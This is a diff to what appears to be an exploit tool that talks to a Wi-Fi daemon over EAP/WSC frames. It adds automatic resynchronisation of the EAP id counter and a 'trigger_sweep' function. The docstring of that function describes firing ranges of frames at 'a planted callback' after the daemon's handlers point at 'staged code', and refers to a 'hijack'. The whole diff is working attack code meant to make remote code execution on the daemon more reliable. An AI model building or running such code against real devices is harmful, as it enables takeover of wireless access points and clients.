@@ -111,6 +111,14 @@ class Reader:
         # fragment. Needed when the WSC_START was a retransmission with a
         # stale id and the daemon's counter is ahead.
         self.resync = False
+        # Do that automatically, once per session, instead of requiring the
+        # flag. A retransmitted WSC_START is common enough that a strict first
+        # fragment fails on a perfectly healthy daemon -- the frame is already
+        # on the air and the FACK carries the counter, so take it. Guarded by
+        # _note_fack() so a parked daemon is still caught, and by the
+        # want-1 check so a retransmitted FACK is still ignored.
+        self.auto_resync = True
+        self.resynced = False
         self.session_started(session_id)
 
     def session_started(self, eap_id):
@@ -140,6 +148,8 @@ class Reader:
         # the warning is not cleared here. parked_id is: a new session restarts
         # the comparison.
         self.parked_id = None
+        # One counter adoption per session: see fack()/_adopt_counter().
+        self.resynced = False
 
     def bump(self) -> int:
         sent = self.tx_id
@@ -202,8 +212,15 @@ class Reader:
             if ev.eap.wsc_opcode != M.WSC_FRAG_ACK or ev.eap.raw_wsc_attrs:
                 continue
             if ev.eap.eap_id != want:
+                first_mismatch = self.parked_id is None
                 if self._note_fack(ev.eap.eap_id, want):
                     return None      # parked: stop waiting, save the airtime
+                # A FACK stamped at want-1 is the retransmission of the frame we
+                # just sent (sta_retrans:527), not a counter we can adopt.
+                if (self.auto_resync and not self.resynced and first_mismatch
+                        and ev.eap.eap_id != ((want - 1) & 0xFF)):
+                    self._adopt_counter(ev.eap.eap_id, want)
+                    return ev
                 continue
             self.last_id = ev.eap.eap_id
             return ev
@@ -296,6 +313,25 @@ class Reader:
                 self.last_id = ev.eap.eap_id
                 return ev
         return None
+
+    def _adopt_counter(self, eap_id: int, expected: int) -> None:
+        """Take the daemon's id as authoritative after one mismatched FACK.
+
+        A retransmitted WSC_START carries a stale id, so the counter we seeded
+        from it can sit behind the daemon's. An MF fragment is accepted unless
+        its id is ``eap_id - 1``, and the FACK is stamped from the daemon's own
+        counter -- so a FACK at an id we did not predict *is* the counter.
+
+        Adopting it keeps the frame we already paid for. This is deliberately
+        once per session and only for the first mismatch: a daemon that repeats
+        the same unexpected id is parked, not merely ahead, and
+        ``_note_fack()`` flags that instead.
+        """
+        self.resynced = True
+        self.tx_id = eap_id & 0xFF
+        self.last_id = self.tx_id
+        self.log(f"[=] resync: daemon answered id {eap_id}, expected "
+                 f"{expected}; adopting its counter")
 
     def _note_fack(self, eap_id: int, expected: int) -> bool:
         """Track a FACK that arrived at an id we did not ask for.
@@ -614,6 +650,7 @@ class Reader:
         if self.resync:
             self.tx_id = ev.eap.eap_id
             self.last_id = ev.eap.eap_id
+            self.resynced = True
         fid = self.bump()
         if self.debug:
             print(f"    [tx] compact frag2 id={fid} len={rest} mf=1")
@@ -840,6 +877,7 @@ class Reader:
         if self.resync:
             self.tx_id = ev.eap.eap_id
             self.last_id = ev.eap.eap_id
+            self.resynced = True
         await self.send(_wsc(self.bump(), bytes(payload[first:]), mf=True))
         ev = await self.fack()
         if ev is None or ev.eap is None:
@@ -855,6 +893,53 @@ class Reader:
         if lev is None or lev.eap is None:
             return None
         return bytes(lev.eap.raw_wsc_attrs)
+
+
+async def trigger_sweep(send, start_id, *, wait=0.6, reassoc=None, log=None,
+                        first=5, second=5, identities=3) -> int:
+    """Fire a spread of EAP ids at a planted callback instead of one computed id.
+
+    Once ``send_data`` (or ``parse_msg``) points at staged code, *any* frame the
+    daemon accepts drives the callback. That makes brute-forcing the trigger id
+    more robust than computing it: after a dropped frame our counter can sit
+    behind the daemon's, and a single computed id then misses entirely.
+
+    Three ranges, with a re-association in the middle -- the association path
+    drives daemon callbacks on its own, which no EAP frame gives you:
+
+        N+1  .. N+5     WSC_MSG, no MF, 16 zero bytes
+        re-assoc        optional ``reassoc`` awaitable
+        N+10 .. N+14    same as the first range
+        N+20 .. N+22    EAP-Response/Identity
+
+    Returns the number of frames sent. Nothing is verified here: callers must
+    still read the result back, because silence after a hijack and a dropped
+    frame are indistinguishable on the air.
+    """
+    sent = 0
+    base = start_id & 0xFF
+
+    async def fire(frame: bytes) -> None:
+        nonlocal sent
+        await send(frame)
+        sent += 1
+        await asyncio.sleep(max(wait, 0.05) / 10)
+
+    for i in range(first):
+        await fire(_wsc((base + 1 + i) & 0xFF, b"\x00" * 16))
+    if reassoc is not None:
+        try:
+            await reassoc()
+        except Exception as exc:      # a failed re-assoc is not fatal here
+            if log:
+                log(f"[-] trigger sweep: re-association failed: {exc}")
+    for i in range(second):
+        await fire(_wsc((base + 10 + i) & 0xFF, b"\x00" * 16))
+    for i in range(identities):
+        await fire(M.eap_identity_response((base + 20 + i) & 0xFF))
+    if log:
+        log(f"[*] trigger sweep: {sent} frames over three id ranges")
+    return sent
 
 
 async def run(args) -> int:
